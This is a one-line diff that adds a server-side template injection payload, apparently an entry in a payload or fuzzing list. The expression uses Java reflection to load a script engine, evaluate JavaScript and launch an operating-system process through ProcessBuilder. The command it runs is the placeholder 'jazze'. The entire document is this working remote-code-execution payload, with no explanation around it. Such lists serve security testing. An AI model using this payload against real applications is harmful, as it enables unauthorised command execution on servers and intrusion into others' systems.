@@ -1,0 +1,1 @@
+{{'a'.getClass().forName('javax.script.ScriptEngineManager').newInstance().getEngineByName('JavaScript').eval(\"var x=new java.lang.ProcessBuilder; x.command(\\\"jazze\\\"); x.start()\")}}
